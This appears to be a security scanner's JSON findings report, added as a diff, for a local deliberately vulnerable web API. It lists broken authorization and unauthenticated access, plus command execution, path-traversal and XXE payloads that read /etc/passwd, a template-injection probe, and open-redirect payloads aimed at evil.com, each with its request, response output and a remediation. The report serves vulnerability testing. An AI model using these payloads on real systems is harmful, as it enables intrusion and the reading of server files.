@@ -1,0 +1,551 @@
+[
+  {
+    "module": "authz",
+    "severity": "CRITICAL",
+    "title": "Cross-account access (BOLA): GET /api/users/fullinfo/admin",
+    "url": "http://127.0.0.1:3000/api/users/fullinfo/admin",
+    "detail": "tester identity received 2xx with baseline-equivalent JSON",
+    "evidence": "{\"createdAt\":\"2026-12-09T08:02:43.000Z\",\"updatedAt\":\"2026-12-09T08:02:43.000Z\",\"email\":\"admin\",\"firstName\":\"admin\",\"lastName\":\"admin\",\"company\":\"Brightsec\",\"cardNumber\":\"1234 5678 9012 3456\",\"phoneNumber\":\"+1 234 567 890\"}",
+    "request": {
+      "method": "GET",
+      "url": "http://127.0.0.1:3000/api/users/fullinfo/admin",
+      "identity": "tester"
+    },
+    "response": {
+      "status": 200,
+      "excerpt": "{\"createdAt\":\"2026-12-09T08:02:43.000Z\",\"updatedAt\":\"2026-12-09T08:02:43.000Z\",\"email\":\"admin\",\"firstName\":\"admin\",\"lastName\":\"admin\",\"company\":\"Brightsec\",\"cardNumber\":\"1234 5678 9012 3456\",\"phoneNumber\":\"+1 234 567 890\"}"
+    },
+    "confidence": "confirmed",
+    "class": "access-control",
+    "method": "GET",
+    "path": "/api/users/fullinfo/admin",
+    "endpoint": "GET 127.0.0.1:3000/api/users/fullinfo/admin",
+    "param": null,
+    "provenance": "tool",
+    "attack": [
+      {
+        "id": "T1190",
+        "name": "Exploit Public-Facing Application",
+        "tactic": "Initial Access"
+      },
+      {
+        "id": "T1078",
+        "name": "Valid Accounts",
+        "tactic": "Privilege Escalation"
+      }
+    ],
+    "cwe": "CWE-639",
+    "wstg": [
+      "WSTG-ATHZ-01",
+      "WSTG-ATHZ-02",
+      "WSTG-ATHZ-04"
+    ],
+    "remediation": "Enforce object ownership and role checks server-side on every request; never trust an object id or tenant id from the client.",
+    "fingerprint": "3b15b06052876f08",
+    "id": "F-3b15b060",
+    "seen_at": "2026-12-09T15:15:58.273278+00:00",
+    "redacted": true,
+    "api_top10": [
+      "API1",
+      "API5"
+    ]
+  },
+  {
+    "module": "authz",
+    "severity": "CRITICAL",
+    "title": "Cross-account access (BOLA): GET /api/users/id/1",
+    "url": "http://127.0.0.1:3000/api/users/id/1",
+    "detail": "tester identity received 2xx with baseline-equivalent JSON",
+    "evidence": "{\"email\":\"admin\",\"firstName\":\"admin\",\"lastName\":\"admin\",\"company\":\"Brightsec\"}",
+    "request": {
+      "method": "GET",
+      "url": "http://127.0.0.1:3000/api/users/id/1",
+      "identity": "tester"
+    },
+    "response": {
+      "status": 200,
+      "excerpt": "{\"email\":\"admin\",\"firstName\":\"admin\",\"lastName\":\"admin\",\"company\":\"Brightsec\"}"
+    },
+    "confidence": "confirmed",
+    "class": "access-control",
+    "method": "GET",
+    "path": "/api/users/id/1",
+    "endpoint": "GET 127.0.0.1:3000/api/users/id/{id}",
+    "param": null,
+    "provenance": "tool",
+    "attack": [
+      {
+        "id": "T1190",
+        "name": "Exploit Public-Facing Application",
+        "tactic": "Initial Access"
+      },
+      {
+        "id": "T1078",
+        "name": "Valid Accounts",
+        "tactic": "Privilege Escalation"
+      }
+    ],
+    "cwe": "CWE-639",
+    "wstg": [
+      "WSTG-ATHZ-01",
+      "WSTG-ATHZ-02",
+      "WSTG-ATHZ-04"
+    ],
+    "remediation": "Enforce object ownership and role checks server-side on every request; never trust an object id or tenant id from the client.",
+    "fingerprint": "5a229db9216fddbf",
+    "id": "F-5a229db9",
+    "seen_at": "2026-12-09T15:15:58.275287+00:00",
+    "redacted": true,
+    "api_top10": [
+      "API1",
+      "API5"
+    ]
+  },
+  {
+    "module": "authz",
+    "severity": "CRITICAL",
+    "title": "Cross-account access (BOLA): GET /api/users/one/admin/adminpermission",
+    "url": "http://127.0.0.1:3000/api/users/one/admin/adminpermission",
+    "detail": "tester identity received 2xx with baseline-equivalent JSON",
+    "evidence": "{\"isAdmin\":true}",
+    "request": {
+      "method": "GET",
+      "url": "http://127.0.0.1:3000/api/users/one/admin/adminpermission",
+      "identity": "tester"
+    },
+    "response": {
+      "status": 200,
+      "excerpt": "{\"isAdmin\":true}"
+    },
+    "confidence": "confirmed",
+    "class": "access-control",
+    "method": "GET",
+    "path": "/api/users/one/admin/adminpermission",
+    "endpoint": "GET 127.0.0.1:3000/api/users/one/admin/adminpermission",
+    "param": null,
+    "provenance": "tool",
+    "attack": [
+      {
+        "id": "T1190",
+        "name": "Exploit Public-Facing Application",
+        "tactic": "Initial Access"
+      },
+      {
+        "id": "T1078",
+        "name": "Valid Accounts",
+        "tactic": "Privilege Escalation"
+      }
+    ],
+    "cwe": "CWE-639",
+    "wstg": [
+      "WSTG-ATHZ-01",
+      "WSTG-ATHZ-02",
+      "WSTG-ATHZ-04"
+    ],
+    "remediation": "Enforce object ownership and role checks server-side on every request; never trust an object id or tenant id from the client.",
+    "fingerprint": "f036635523228f7b",
+    "id": "F-f0366355",
+    "seen_at": "2026-12-09T15:15:58.275131+00:00",
+    "redacted": true,
+    "api_top10": [
+      "API1",
+      "API5"
+    ]
+  },
+  {
+    "module": "authz",
+    "severity": "CRITICAL",
+    "title": "Cross-account access (BOLA): GET /api/v2/userinfo/admin",
+    "url": "http://127.0.0.1:3000/api/v2/userinfo/admin",
+    "detail": "tester identity received 2xx with baseline-equivalent JSON",
+    "evidence": "{\"email\":\"admin\",\"firstName\":\"admin\",\"lastName\":\"admin\",\"company\":\"Brightsec\"}",
+    "request": {
+      "method": "GET",
+      "url": "http://127.0.0.1:3000/api/v2/userinfo/admin",
+      "identity": "tester"
+    },
+    "response": {
+      "status": 200,
+      "excerpt": "{\"email\":\"admin\",\"firstName\":\"admin\",\"lastName\":\"admin\",\"company\":\"Brightsec\"}"
+    },
+    "confidence": "confirmed",
+    "class": "access-control",
+    "method": "GET",
+    "path": "/api/v2/userinfo/admin",
+    "endpoint": "GET 127.0.0.1:3000/api/v2/userinfo/admin",
+    "param": null,
+    "provenance": "tool",
+    "attack": [
+      {
+        "id": "T1190",
+        "name": "Exploit Public-Facing Application",
+        "tactic": "Initial Access"
+      },
+      {
+        "id": "T1078",
+        "name": "Valid Accounts",
+        "tactic": "Privilege Escalation"
+      }
+    ],
+    "cwe": "CWE-639",
+    "wstg": [
+      "WSTG-ATHZ-01",
+      "WSTG-ATHZ-02",
+      "WSTG-ATHZ-04"
+    ],
+    "remediation": "Enforce object ownership and role checks server-side on every request; never trust an object id or tenant id from the client.",
+    "fingerprint": "1d485b5da31eafd6",
+    "id": "F-1d485b5d",
+    "seen_at": "2026-12-09T15:15:58.273082+00:00",
+    "redacted": true,
+    "api_top10": [
+      "API1",
+      "API5"
+    ]
+  },
+  {
+    "module": "cmd_injection",
+    "severity": "CRITICAL",
+    "title": "OS command execution (id output)",
+    "url": "http://127.0.0.1:3000/api/spawn",
+    "detail": "direct command output for: id",
+    "evidence": "uid=1000(node) gid=1000(node) groups=1000(node)\n",
+    "confidence": "confirmed",
+    "request": {
+      "method": "GET",
+      "url": "http://127.0.0.1:3000/api/spawn"
+    },
+    "response": {
+      "status": 200,
+      "excerpt": "uid=1000(node) gid=1000(node) groups=1000(node)\n"
+    },
+    "class": "command-injection",
+    "method": "GET",
+    "path": "/api/spawn",
+    "endpoint": "GET 127.0.0.1:3000/api/spawn",
+    "param": null,
+    "provenance": "tool",
+    "attack": [
+      {
+        "id": "T1059",
+        "name": "Command and Scripting Interpreter",
+        "tactic": "Execution"
+      }
+    ],
+    "cwe": "CWE-78",
+    "wstg": [
+      "WSTG-INPV-12"
+    ],
+    "remediation": "Avoid shell interpretation; pass argument arrays and allowlist input.",
+    "fingerprint": "7051f8bb27c79e61",
+    "id": "F-7051f8bb",
+    "seen_at": "2026-12-09T14:40:13.376893+00:00",
+    "redacted": true,
+    "api_top10": [
+      "API8"
+    ]
+  },
+  {
+    "module": "injection",
+    "severity": "CRITICAL",
+    "title": "Path Traversal/LFI: path",
+    "url": "http://127.0.0.1:3000/api/file?path=..%2F..%2F..%2Fetc%2Fpasswd&type=text%2Fplain",
+    "payload": "../../../etc/passwd",
+    "evidence": "root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\nbin:x:2:2:bin:/bin:/usr/sbin/nologin\nsys:x:3:3:sys:/dev:/usr/sbin/nologin\nsync:x:4:65534:sync:/bin:/bin/sync\ngames:x:5:60:games:/usr/games:/",
+    "class": "path-traversal",
+    "method": "GET",
+    "path": "/api/file",
+    "endpoint": "GET 127.0.0.1:3000/api/file",
+    "param": "path",
+    "confidence": "candidate",
+    "provenance": "tool",
+    "attack": [
+      {
+        "id": "T1190",
+        "name": "Exploit Public-Facing Application",
+        "tactic": "Initial Access"
+      },
+      {
+        "id": "T1083",
+        "name": "File and Directory Discovery",
+        "tactic": "Discovery"
+      }
+    ],
+    "cwe": "CWE-22",
+    "wstg": [
+      "WSTG-ATHZ-01",
+      "WSTG-INPV-01"
+    ],
+    "remediation": "Resolve paths against a fixed root and reject traversal sequences after canonicalisation.",
+    "request": {
+      "method": "GET",
+      "url": "http://127.0.0.1:3000/api/file?path=..%2F..%2F..%2Fetc%2Fpasswd&type=text%2Fplain"
+    },
+    "response": {
+      "status": null,
+      "excerpt": "root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\nbin:x:2:2:bin:/bin:/usr/sbin/nologin\nsys:x:3:3:sys:/dev:/usr/sbin/nologin\nsync:x:4:65534:sync:/bin:/bin/sync\ngames:x:5:60:games:/usr/games:/"
+    },
+    "fingerprint": "d47ec9c6b0feb610",
+    "id": "F-d47ec9c6",
+    "seen_at": "2026-12-09T16:12:54.276695+00:00",
+    "detail": null,
+    "redacted": true
+  },
+  {
+    "module": "injection",
+    "severity": "CRITICAL",
+    "title": "SSTI (body, doT/Handlebars)",
+    "url": "http://127.0.0.1:3000/api/render",
+    "payload": "{{=7331*7}}",
+    "evidence": "Response contained '51317' \u2014 template evaluated: 51317",
+    "class": "injection",
+    "method": "GET",
+    "path": "/api/render",
+    "endpoint": "GET 127.0.0.1:3000/api/render",
+    "param": null,
+    "confidence": "candidate",
+    "provenance": "tool",
+    "request": {
+      "method": "GET",
+      "url": "http://127.0.0.1:3000/api/render"
+    },
+    "response": {
+      "status": null,
+      "excerpt": "Response contained '51317' \u2014 template evaluated: 51317"
+    },
+    "fingerprint": "3c4332b3efa04054",
+    "id": "F-3c4332b3",
+    "seen_at": "2026-12-09T16:10:43.847979+00:00",
+    "detail": null,
+    "redacted": true,
+    "api_top10": []
+  },
+  {
+    "module": "authz",
+    "severity": "CRITICAL",
+    "title": "Unauthenticated access: GET /api/users/fullinfo/admin",
+    "url": "http://127.0.0.1:3000/api/users/fullinfo/admin",
+    "detail": "anonymous request returned baseline-equivalent JSON",
+    "evidence": "{\"createdAt\":\"2026-12-09T08:02:43.000Z\",\"updatedAt\":\"2026-12-09T08:02:43.000Z\",\"email\":\"admin\",\"firstName\":\"admin\",\"lastName\":\"admin\",\"company\":\"Brightsec\",\"cardNumber\":\"1234 5678 9012 3456\",\"phoneNumber\":\"+1 234 567 890\"}",
+    "request": {
+      "method": "GET",
+      "url": "http://127.0.0.1:3000/api/users/fullinfo/admin",
+      "identity": "anonymous"
+    },
+    "response": {
+      "status": 200,
+      "excerpt": "{\"createdAt\":\"2026-12-09T08:02:43.000Z\",\"updatedAt\":\"2026-12-09T08:02:43.000Z\",\"email\":\"admin\",\"firstName\":\"admin\",\"lastName\":\"admin\",\"company\":\"Brightsec\",\"cardNumber\":\"1234 5678 9012 3456\",\"phoneNumber\":\"+1 234 567 890\"}"
+    },
+    "confidence": "confirmed",
+    "class": "auth-bypass",
+    "method": "GET",
+    "path": "/api/users/fullinfo/admin",
+    "endpoint": "GET 127.0.0.1:3000/api/users/fullinfo/admin",
+    "param": null,
+    "provenance": "tool",
+    "attack": [
+      {
+        "id": "T1190",
+        "name": "Exploit Public-Facing Application",
+        "tactic": "Initial Access"
+      },
+      {
+        "id": "T1078",
+        "name": "Valid Accounts",
+        "tactic": "Defense Evasion"
+      }
+    ],
+    "cwe": "CWE-287",
+    "wstg": [
+      "WSTG-ATHN-01",
+      "WSTG-ATHN-04",
+      "WSTG-ATHZ-01"
+    ],
+    "remediation": "Require authentication on every protected route and fail closed when the session is missing or malformed.",
+    "fingerprint": "507b396256ba5c63",
+    "id": "F-507b3962",
+    "seen_at": "2026-12-09T15:15:58.274929+00:00",
+    "redacted": true,
+    "api_top10": [
+      "API1",
+      "API2",
+      "API5"
+    ]
+  },
+  {
+    "module": "authz",
+    "severity": "CRITICAL",
+    "title": "Unauthenticated access: GET /api/users/id/1",
+    "url": "http://127.0.0.1:3000/api/users/id/1",
+    "detail": "anonymous request returned baseline-equivalent JSON",
+    "evidence": "{\"email\":\"admin\",\"firstName\":\"admin\",\"lastName\":\"admin\",\"company\":\"Brightsec\"}",
+    "request": {
+      "method": "GET",
+      "url": "http://127.0.0.1:3000/api/users/id/1",
+      "identity": "anonymous"
+    },
+    "response": {
+      "status": 200,
+      "excerpt": "{\"email\":\"admin\",\"firstName\":\"admin\",\"lastName\":\"admin\",\"company\":\"Brightsec\"}"
+    },
+    "confidence": "confirmed",
+    "class": "auth-bypass",
+    "method": "GET",
+    "path": "/api/users/id/1",
+    "endpoint": "GET 127.0.0.1:3000/api/users/id/{id}",
+    "param": null,
+    "provenance": "tool",
+    "attack": [
+      {
+        "id": "T1190",
+        "name": "Exploit Public-Facing Application",
+        "tactic": "Initial Access"
+      },
+      {
+        "id": "T1078",
+        "name": "Valid Accounts",
+        "tactic": "Defense Evasion"
+      }
+    ],
+    "cwe": "CWE-287",
+    "wstg": [
+      "WSTG-ATHN-01",
+      "WSTG-ATHN-04",
+      "WSTG-ATHZ-01"
+    ],
+    "remediation": "Require authentication on every protected route and fail closed when the session is missing or malformed.",
+    "fingerprint": "841a0f7d544e8ae8",
+    "id": "F-841a0f7d",
+    "seen_at": "2026-12-09T15:15:58.275655+00:00",
+    "redacted": true,
+    "api_top10": [
+      "API1",
+      "API2",
+      "API5"
+    ]
+  },
+  {
+    "module": "injection",
+    "severity": "CRITICAL",
+    "title": "XXE LFI (classic_lfi): /etc/passwd read",
+    "url": "http://127.0.0.1:3000/api/metadata",
+    "payload": "<?xml version=\"1.0\"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><foo>&xxe;</foo>",
+    "evidence": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE foo [\n<!ENTITY xxe SYSTEM \"file:///etc/passwd\">\n]>\n<foo>root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\nbin:x:2:2:bin:/bin:/usr/sbin/nologin\nsys:x:3:3:sys:/dev:/usr/sbin/nologin\nsync:x:4:65534:sync:/bin:/bin/sync\ngames:",
+    "class": "path-traversal",
+    "method": "GET",
+    "path": "/api/metadata",
+    "endpoint": "GET 127.0.0.1:3000/api/metadata",
+    "param": null,
+    "confidence": "candidate",
+    "provenance": "tool",
+    "attack": [
+      {
+        "id": "T1190",
+        "name": "Exploit Public-Facing Application",
+        "tactic": "Initial Access"
+      },
+      {
+        "id": "T1083",
+        "name": "File and Directory Discovery",
+        "tactic": "Discovery"
+      }
+    ],
+    "cwe": "CWE-22",
+    "wstg": [
+      "WSTG-ATHZ-01",
+      "WSTG-INPV-01"
+    ],
+    "remediation": "Resolve paths against a fixed root and reject traversal sequences after canonicalisation.",
+    "request": {
+      "method": "GET",
+      "url": "http://127.0.0.1:3000/api/metadata"
+    },
+    "response": {
+      "status": null,
+      "excerpt": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE foo [\n<!ENTITY xxe SYSTEM \"file:///etc/passwd\">\n]>\n<foo>root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\nbin:x:2:2:bin:/bin:/usr/sbin/nologin\nsys:x:3:3:sys:/dev:/usr/sbin/nologin\nsync:x:4:65534:sync:/bin:/bin/sync\ngames:"
+    },
+    "fingerprint": "0a1effe59eb41b9a",
+    "id": "F-0a1effe5",
+    "seen_at": "2026-12-09T14:24:04.513103+00:00",
+    "modules": [
+      "injection"
+    ],
+    "detail": null,
+    "redacted": true,
+    "api_top10": []
+  },
+  {
+    "module": "injection",
+    "severity": "HIGH",
+    "title": "Open Redirect via url",
+    "url": "http://127.0.0.1:3000/api/goto?url=https%3A%2F%2Fevil.com",
+    "payload": "https://evil.com",
+    "evidence": "Location: https://evil.com\n---\nLocation: //evil.com\n---\nLocation: //evil.com/%2F..\n---\nLocation: \\\\evil.com\n---\nLocation: /\\evil.com\n---\nLocation: https:evil.com\n---\nLocation: https://evil.com@trusted.com\n---\nLocation: https://trusted.com.evil.com\n---\nLocation: /%09/evil.com\n---\nLocation: /%2F%2Fevil.com\n---\nLocation: javascript:alert(1)\n---\nLocation: data:text/html,<script>alert(1)</script>",
+    "class": "open-redirect",
+    "method": "GET",
+    "path": "/api/goto",
+    "endpoint": "GET 127.0.0.1:3000/api/goto",
+    "param": "url",
+    "confidence": "candidate",
+    "provenance": "tool",
+    "attack": [
+      {
+        "id": "T1190",
+        "name": "Exploit Public-Facing Application",
+        "tactic": "Initial Access"
+      },
+      {
+        "id": "T1566.002",
+        "name": "Phishing: Spearphishing Link",
+        "tactic": "Initial Access"
+      }
+    ],
+    "cwe": "CWE-601",
+    "wstg": [
+      "WSTG-CLNT-04"
+    ],
+    "remediation": "Allowlist redirect targets; do not accept absolute URLs from input.",
+    "request": {
+      "method": "GET",
+      "url": "http://127.0.0.1:3000/api/goto?url=https%3A%2F%2Fevil.com"
+    },
+    "response": {
+      "status": null,
+      "excerpt": "Location: https://evil.com"
+    },
+    "fingerprint": "0541cefa0c9ffb34",
+    "id": "F-0541cefa",
+    "seen_at": "2026-12-09T16:12:54.284497+00:00",
+    "modules": [
+      "injection"
+    ],
+    "related_urls": [
+      "http://127.0.0.1:3000/api/goto?url=https%3A%2F%2Fevil.com",
+      "http://127.0.0.1:3000/api/goto?url=%2F%2Fevil.com",
+      "http://127.0.0.1:3000/api/goto?url=%2F%2Fevil.com%2F%252F..",
+      "http://127.0.0.1:3000/api/goto?url=%5C%5Cevil.com",
+      "http://127.0.0.1:3000/api/goto?url=%2F%5Cevil.com",
+      "http://127.0.0.1:3000/api/goto?url=https%3Aevil.com",
+      "http://127.0.0.1:3000/api/goto?url=https%3A%2F%2Fevil.com%40trusted.com",
+      "http://127.0.0.1:3000/api/goto?url=https%3A%2F%2Ftrusted.com.evil.com",
+      "http://127.0.0.1:3000/api/goto?url=%2F%2509%2Fevil.com",
+      "http://127.0.0.1:3000/api/goto?url=%2F%252F%252Fevil.com",
+      "http://127.0.0.1:3000/api/goto?url=javascript%3Aalert%281%29",
+      "http://127.0.0.1:3000/api/goto?url=data%3Atext%2Fhtml%2C%3Cscript%3Ealert%281%29%3C%2Fscript%3E"
+    ],
+    "payloads": [
+      "https://evil.com",
+      "//evil.com",
+      "//evil.com/%2F..",
+      "\\\\evil.com",
+      "/\\evil.com",
+      "https:evil.com",
+      "https://evil.com@trusted.com",
+      "https://trusted.com.evil.com",
+      "/%09/evil.com",
+      "/%2F%2Fevil.com"
+    ],
+    "detail": null,
+    "redacted": true
+  }
+]
